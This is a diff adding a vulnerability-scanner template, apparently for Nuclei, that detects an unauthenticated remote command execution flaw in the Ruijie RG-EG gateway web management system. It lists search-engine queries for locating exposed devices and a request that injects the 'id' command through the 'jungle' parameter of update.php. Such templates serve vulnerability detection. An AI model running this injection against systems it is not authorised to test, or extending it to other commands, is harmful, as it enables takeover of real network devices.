@@ -1,0 +1,27 @@
+id: ruijie-rg-eg-web-mis-rce
+info:
+    name: 锐捷RG-EG易网关WEB管理系统存在RCE漏洞
+    author: xlens
+    severity: critical
+    description: |-
+        锐捷RG-EG易网关WEB管理系统前台RCE存在命令执行漏洞，未经身份认证的攻击者可执行任意命令控制服务器权限。
+        Fofa: body="请输入您的RG-EG易网关的用户名和密码"
+        Hunter: web.body="请输入您的RG-EG易网关的用户名和密码"
+        Zoomeye: "请输入您的RG-EG易网关的用户名和密码"
+    reference:
+        - https://github.com/xinyisleep/pocscan/blob/ee0c74e68ec95b82a4e4ebcdb961d6ed18a44b77/%E9%94%90%E6%8D%B7/%E9%94%90%E6%8D%B7_EG%E6%98%93%E7%BD%91%E5%85%B3_WEB%E7%AE%A1%E7%90%86%E7%B3%BB%E7%BB%9F_%E5%89%8D%E5%8F%B0RCE.py
+    tags: xlens-seed,ruijie-rg-eg-web-mis-rce,ruijie,rce
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/update.php?jungle=id'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: regex
+          part: body
+          regex:
+            - ((u|g)id|groups)=[0-9]{1,4}\([a-z0-9]+\)
